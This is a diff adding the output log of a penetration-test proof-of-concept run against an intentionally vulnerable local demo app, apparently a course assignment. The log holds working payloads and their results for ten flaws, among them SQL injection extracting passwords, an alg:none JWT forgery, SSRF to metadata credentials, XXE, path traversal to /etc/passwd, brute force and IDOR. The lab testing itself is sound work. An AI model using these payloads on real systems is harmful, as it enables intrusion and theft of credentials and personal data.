@@ -1,0 +1,70 @@
+======================================================================
+VAPT PoC run against VULNERABLE app (SECURE_MODE=0)
+======================================================================
+----------------------------------------------------------------------
+[V01] GET http://127.0.0.1:5000/api/products/search?q=x%25%27%20UNION%20SELECT%20id%2C%20username%20%7C%7C%20%27%3A%27%20%7C%7C%20password%2C%200%20FROM%20users%20--%20
+[V01] extracted credentials from users table: ['alice:Alice#2024', 'bob:Bob#Secret9', 'admin:S3cr3t-Admin!']
+[V01] RESULT: VULNERABLE - data exfiltrated
+----------------------------------------------------------------------
+[V02] forged alg:none token: eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIzIiwidXNlcm5hbWUiOiJhdHRhY2tlciIsInJvbGUiOiJhZG1pbiJ9.
+[V02] GET /api/admin -> 200 {"message":"welcome admin","secret":"fleet master config"}
+[V02] RESULT: VULNERABLE - forged admin accepted
+----------------------------------------------------------------------
+[V03] GET http://127.0.0.1:5000/api/fetch?url=http%3A//127.0.0.1%3A5000/internal/metadata
+[V03] server fetched internal resource -> {"AccessKeyId":"ASIAINTERNALONLYKEY","SecretAccessKey":"internal-only-secret-should-never-leak","Token":"internal-session-token","role":"fleet-ecs-task"}
+
+[V03] (prod target would be http://169.254.169.254/latest/meta-data/)
+[V03] RESULT: VULNERABLE - internal creds leaked
+----------------------------------------------------------------------
+[V04] POST /api/import with external entity -> file:///home/user/entregable-02-vapt/secret_internal.txt
+[V04] disclosed file content:
+FLEETSEC-INTERNAL (demo target for V04 XXE and V06 Path Traversal)
+db_password=Pg#Intern4l-DEMO
+flag=INTERNAL_FILE_DISCLOSED
+[V04] RESULT: VULNERABLE - local file exfiltrated
+----------------------------------------------------------------------
+[V05] before: {'id': 1, 'role': 'user', 'username': 'alice'}
+[V05] POST /api/profile {'role':'admin'} -> {'updated': {'email': 'alice@fleetsec.co', 'id': 1, 'role': 'admin', 'username': 'alice'}}
+[V05] after: {'id': 1, 'role': 'admin', 'username': 'alice'}
+[V05] RESULT: VULNERABLE - privilege escalated
+----------------------------------------------------------------------
+[V06] GET http://127.0.0.1:5000/api/download?file=../../../../../../../../etc/passwd
+[V06] /etc/passwd first line: root:x:0:0:root:/root:/bin/bash
+[V06] RESULT: VULNERABLE - arbitrary file read
+----------------------------------------------------------------------
+[V07] attempt 1 '123456' -> 401
+[V07] attempt 2 'password' -> 401
+[V07] attempt 3 'qwerty' -> 401
+[V07] attempt 4 'admin' -> 401
+[V07] attempt 5 'letmein' -> 401
+[V07] attempt 6 'fleet' -> 401
+[V07] attempt 7 'bob2023' -> 401
+[V07] attempt 8 'Bob#Secret9' -> 200 SUCCESS
+[V07] RESULT: VULNERABLE - brute forced in 8 tries
+----------------------------------------------------------------------
+[V08] POST /api/support with PII: {'name': 'Carlos Ruiz', 'email': 'carlos.ruiz@example.co', 'cedula': '1098765432', 'message': 'mi clave es Hola#2024'}
+[V08] log lines written:
+    2026-12-07 08:08:34,611 INFO support ticket received: {'name': 'Carlos Ruiz', 'email': 'carlos.ruiz@example.co', 'cedula': '1098765432', 'message': 'mi clave es Hola#2024'}
+    2026-12-07 08:08:34,611 WARNING notify agent about ticket from carlos.ruiz@example.co
+[V08] RESULT: VULNERABLE - PII in clear text
+----------------------------------------------------------------------
+[V09] alice GET /api/orders/2 -> 200 {"order":{"address":"Carrera 9 #10-11, Medellin","id":2,"item":"Dashcam FS-Cam","total":89.5,"user_id":2}}
+[V09] RESULT: VULNERABLE - read another user order
+----------------------------------------------------------------------
+[V10] secret recovered from app/config.py: 'sup3r-s3cr3t-jwt-key-DO-NOT-SHARE'
+[V10] forged HS256 admin token accepted -> 200 {"message":"welcome admin","secret":"fleet master config"}
+[V10] integration status: {'access_key_id': 'AKIA...MPLE', 'configured': True, 'provider': 's3', 'source': 'hardcoded-in-source'}
+[V10] RESULT: VULNERABLE - secret in source enables forgery
+======================================================================
+SUMMARY (True = vulnerability confirmed/exploited)
+  v01: EXPLOITED
+  v02: EXPLOITED
+  v03: EXPLOITED
+  v04: EXPLOITED
+  v05: EXPLOITED
+  v06: EXPLOITED
+  v07: EXPLOITED
+  v08: EXPLOITED
+  v09: EXPLOITED
+  v10: EXPLOITED
+  total exploited: 10/10
